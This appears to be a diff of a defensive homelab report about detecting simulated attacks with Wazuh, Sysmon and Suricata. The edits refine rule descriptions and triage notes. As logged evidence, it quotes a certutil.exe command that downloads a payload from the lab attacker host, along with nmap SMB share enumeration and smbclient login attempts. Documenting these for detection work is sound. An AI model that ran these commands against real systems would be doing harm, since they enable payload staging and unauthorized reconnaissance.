@@ -3,7 +3,7 @@
 > **Author:** Jaswanth  
 > **Stack:** Wazuh `v4.14.8` (All-in-One) + Sysmon + Real-Time FIM + Suricata `v8.0.9` NIDS  
 > **Last Updated:** December 2026  
-> **Status:** Phase 3 Complete — Host (`11/12`, `91.7%`) + Network (`2/2` Suricata signatures verified via Rule `86601`)
+> **Status:** Phase 3 Complete — Host (`11/12`, `91.7%` — counts Attack 11 via replacement `certutil.exe` `11b` after HTTP beacon `11a` was missed on host) + Network (`2/2` Suricata signatures verified via Rule `86601`)
 
 ---
 
@@ -12,7 +12,7 @@
 This report documents an isolated QEMU/KVM Security Operations Center (SOC) homelab (`192.168.100.0/24`) correlating **host telemetry** and **network intrusion detection** inside **Wazuh v4.14.8**:
 
 - **Phase 1 (Attacks 1–5):** Baseline evaluation across SSH brute force, Nmap scanning, RDP brute force, Mimikatz, and EICAR (`3/5`, `60%`).
-- **Phase 2 (Attack 4 Remediation + Attacks 6–12):** Added Sysmon, real-time Linux FIM, and custom rules `100100`–`100110` (`11/12`, `91.7%` host coverage).
+- **Phase 2 (Attack 4 Remediation + Attacks 6–12):** Added Sysmon, real-time Linux FIM, and custom rules `100100`–`100110` (`11/12`, `91.7%` host coverage — counting Attack 11 via the replacement `certutil.exe` technique `11b` after the original HTTP C2 beacon `11a` was missed on the host).
 - **Phase 3 (Suricata v8.0.9 NIDS):** Added network-layer IDS monitoring `192.168.100.0/24` with `/var/log/suricata/eve.json` ingested into Wazuh via built-in Rule `86601` — closing the **Attack 11a HTTP C2 beacon** blind spot (`sid:1000002`) and adding wire-level **Attack 12 SMB scan** detection (`sid:1000001`).
 
 ### Architecture Diagram
@@ -68,7 +68,7 @@ flowchart LR
 | **10** | Registry Run-Key Persistence | `win10` (local) | `T1547.001` | `92302` (**6**), `92041` (**10**), `100106` (**12**) | — | Sysmon EID `13` | Detected |
 | **11a** | HTTP C2 Beacon (`GET /beacon`) | `win10` → `kali:80` | `T1071.001` | `rule: null` *(gap)* | **`86601`** / `sid:1000002` (**3**) | Sysmon `3` + Suricata | **Closed (NIDS)** |
 | **11b** | Ingress Transfer (`certutil.exe`) | `win10` ← `kali:80` | `T1105` | `100109` (**12**) | — | Win Event `4688` | Detected |
-| **12** | Attempted SMB Access & Recon (`445/tcp`) | `kali` → `win10:445` | `T1021.002` *(attempted)*, `T1135` | `100110` (**10**) | **`86601`** / `sid:1000001` (**3**) | Event `4625` + Suricata | **Host + NIDS** |
+| **12** | Attempted SMB Access & Recon (`445/tcp`) | `kali` → `win10:445` | `T1021.002` *(attempted)*, `T1135` | `100110` (**10**) *(any `4625` Type `3`)* | **`86601`** / `sid:1000001` (**3**) | Event `4625` + Suricata | **Host + NIDS** |
 
 > Custom rules reference: [`setup-and-lab-architecture/local_rules.xml`](../setup-and-lab-architecture/local_rules.xml) and [`setup-and-lab-architecture/suricata-local.rules`](../setup-and-lab-architecture/suricata-local.rules).
 
@@ -105,9 +105,9 @@ Standardized Tier 1/2 triage flow applied to the correlated **Attack 12 / Attack
 | :--- | :--- | :--- |
 | **1. Alert** | Triggering rule ID, timestamp, sensor/agent, src → dst | `21:24:58` — Rule `86601` (`sid:1000001`, Level `3`) on `kali-attacker`: TCP SYN `192.168.100.204 → 192.168.100.81:445`. Followed at `21:26:36` by `sid:1000002`: HTTP `GET /beacon` `192.168.100.81 → 192.168.100.204:80`. |
 | **2. Initial Triage** | Confirm asset roles, check if traffic is authorized, scope time window (±15 min) | Confirmed `192.168.100.81` (`win10-victim`) is a workstation and `192.168.100.204` is an unauthorized peer (no approved scan/change ticket). Pivoted to host logs for both IPs. |
-| **3. Evidence Examined** | Network (`eve.json`), Windows Security (`4625`, `4688`), Sysmon (`3`, `13`), FIM | • Suricata `eve.json` / `alerts.json` (`sid:1000001`, `1000002`)<br/>• `win10-victim` Event `4625` Logon Type `3` (Rule `100110`): failed SMB auth for `bercht`, `Administrator`, `backdoor` from `192.168.100.204`; anonymous `smbclient -N` returned `NT_STATUS_ACCESS_DENIED`<br/>• `win10-victim` Event `4688` (Rule `100109`): `certutil.exe -urlcache -split -f http://192.168.100.204/payload.txt C:\Windows\Temp\payload.txt` |
-| **4. Findings** | Confirmed behavior vs. unconfirmed/failed attempts | **True Positive — Failed SMB probing + confirmed HTTP beacon & LOLBin staging.** Note: SMB evidence shows **scan and failed auth only** (`4625`); *no* successful SMB logon or lateral movement occurred. Separate host telemetry confirmed outbound `GET /beacon` (`404`) and `certutil.exe` download attempt. |
-| **5. Severity** | Final incident severity & justification | **High / Critical (Escalated to Level `12`)** — network alerts alone are Level `3`, failed SMB auth is Level `10` (`100110`), and confirmed LOLBin ingress (`100109`, `T1105`) escalates overall handling to Critical. |
+| **3. Evidence Examined** | Network (`eve.json`), Windows Security (`4625`, `4688`), Sysmon (`3`, `13`), FIM | • Suricata `eve.json` / `alerts.json` (`sid:1000001`, `1000002`)<br/>• `win10-victim` Event `4625` Logon Type `3` (Rule `100110`, which matches *any* failed Type `3` logon — not SMB-specific): failed auth during Attack 12 `smbclient` tests for `bercht`, `Administrator`, `backdoor` from `192.168.100.204`; anonymous `smbclient -N` returned `NT_STATUS_ACCESS_DENIED`<br/>• `win10-victim` Event `4688` (Rule `100109`): `certutil.exe -urlcache -split -f http://192.168.100.204/payload.txt C:\Windows\Temp\payload.txt` |
+| **4. Findings** | Confirmed behavior vs. unconfirmed/failed attempts | **True Positive — Failed SMB probing + confirmed HTTP beacon & LOLBin staging.** Note: SMB evidence shows **scan and failed auth only** (`4625`); *no* successful SMB logon or lateral movement occurred (and Rule `100110` itself matches any failed Type `3` logon, not SMB specifically). Separate host telemetry confirmed outbound `GET /beacon` (`404`) and `certutil.exe` download attempt. |
+| **5. Severity** | Final incident severity & justification | **High / Critical (Escalated to Level `12`)** — network alerts alone are Level `3`, failed network logon (`4625` Type `3`) is Level `10` (`100110`), and confirmed LOLBin ingress (`100109`, `T1105`) escalates overall handling to Critical. |
 | **6. Recommended Response** | Containment, eradication, recovery, detection tuning | 1. Isolate `192.168.100.81` and block `192.168.100.204` on host/perimeter firewalls.<br/>2. Delete `C:\Windows\Temp\payload.txt` and clear `certutil` cache.<br/>3. Hunt for persistence (`schtasks`, `HKCU\...\Run`, rogue local accounts) and reset targeted credentials (`bercht`, `Administrator`).<br/>4. Promote high-confidence Suricata SIDs to Level `10`–`12` child rules and add `4625` burst aggregation. |
 
 ---
@@ -117,7 +117,7 @@ Standardized Tier 1/2 triage flow applied to the correlated **Attack 12 / Attack
 | Tier / Severity | Rules | Triage Rationale & SLA |
 | :--- | :--- | :--- |
 | **Level 3–7** *(Contextual / Low–Medium)* | `86601` (raw Suricata), `5402` (`sudo`), `550` (FIM), `92302` | Built-in base signals for correlation and hunting. Low individually because noisy or non-malicious alone; reviewed in queues or elevated via child rules. |
-| **Level 10** *(High Priority)* | `5712`, `100104`, `100105`, `100110`, `92041` | Brute force, SMB probing, scheduled tasks, or rogue account creation — strong indicator of active tampering or recon. Immediate Tier 1/2 validation. |
+| **Level 10** *(High Priority)* | `5712`, `100104`, `100105`, `100110`, `92041` | Brute force, failed network logons (`4625` Type `3`), scheduled tasks, or rogue account creation — potential tampering or recon (`100110` matches *any* failed Type `3` logon, not SMB alone). Immediate Tier 1/2 validation. |
 | **Level 12** *(Critical)* | `100100`, `100101`, `100103`, `100106`, `100109` | High-confidence credential dumping, encoded PowerShell, Run-key persistence, or LOLBin staging. Escalate immediately for containment and scoping. |
 
 > **Tuning Note:** Suricata alerts currently inherit Wazuh's default Level `3` (`86601`). In production, wrap high-confidence SIDs (`1000001`/`1000002`) in custom child rules (`<if_sid>86601</if_sid>`) to promote them to Level `10`–`12`.
@@ -195,10 +195,10 @@ One primary proof screenshot per attack; additional captures live in [`screensho
 
 ### Attack 12 — Attempted SMB Access & Recon (`T1021.002` *attempted*, `T1135`) · Rule `100110` (Level `10`) + Suricata `sid:1000001`
 - [`12_smb_lateral_movement.sh`](../attacks/12_smb_lateral_movement.sh): `nmap -p 445 --script smb-enum-shares 192.168.100.81` + `smbclient` auth tests against `ADMIN$` and `C$`.
-- **Evidence Scope:** Captured TCP/445 SYN scan (`sid:1000001`) and **failed** SMB authentication (`Event 4625`, Logon Type `3`, Rule `100110`; anonymous `-N` returned `NT_STATUS_ACCESS_DENIED`). **No successful lateral movement or share access occurred.**
+- **Evidence Scope:** Captured TCP/445 SYN scan (`sid:1000001`) and **failed** authentication (`Event 4625`, Logon Type `3`, Rule `100110`; anonymous `-N` returned `NT_STATUS_ACCESS_DENIED`). **No successful lateral movement or share access occurred.** Note: Rule `100110` only checks `if_sid 60122` + `logonType == 3`, so it fires on *any* failed Windows network logon (not SMB specifically — e.g., WinRM, RPC, or RDP NLA would also trigger it); the deployed rule's description in the Phase 2 screenshot (`Potential SMB lateral movement / failed network logon...`) overclaims its actual detection scope.
 - More: [100110 terminal](../screenshots/attack12-terminal-rule-100110.png)
 
-![Attack 12 — Rule 100110 SMB failed network logons](../screenshots/attack12-dashboard-rule-100110.png)
+![Attack 12 — Rule 100110 failed network logons (Event 4625, Logon Type 3)](../screenshots/attack12-dashboard-rule-100110.png)
 
 ---
 
@@ -207,6 +207,7 @@ One primary proof screenshot per attack; additional captures live in [`screensho
 - **PoC Sensor Placement:** Suricata ran directly on `kali-attacker` as a proof-of-concept sensor. In a realistic SOC design, deploy a **dedicated passive sensor VM** receiving mirrored/SPAN traffic from the virtual switch so attackers cannot tamper with or blind their own monitor.
 - **Full-Port Scan Signature:** `sid:1000001` specifically detects TCP/445 SYN scans. Adding a generalized port-sweep threshold rule (or Enabling Emerging Threats ruleset) would close Attack 2's full `-p-` scan gap completely.
 - **Additional Hardening:**
+  - Rename/narrow Rule `100110` — it currently fires on *any* failed `Event 4625` Logon Type `3`, so rename its description from "SMB lateral movement" to "Failed Windows network logon (Type 3)" and correlate with port `445` / Suricata `sid:1000001` before labeling activity as SMB.
   - Wrap Suricata SIDs in custom Wazuh child rules (`<if_sid>86601</if_sid>`) to raise priority from Level `3` to `10`–`12`.
   - Fix the Sysmon EID `3` parent-rule mapping (`61605` / `sysmon_event3`) and validate with `wazuh-logtest`.
   - Enable Sensitive Privilege Use auditing (`Event 4673`), VirusTotal hash enrichment for FIM, `4625` brute-force aggregation rules, and WDAC/AppLocker restrictions on `certutil.exe`.
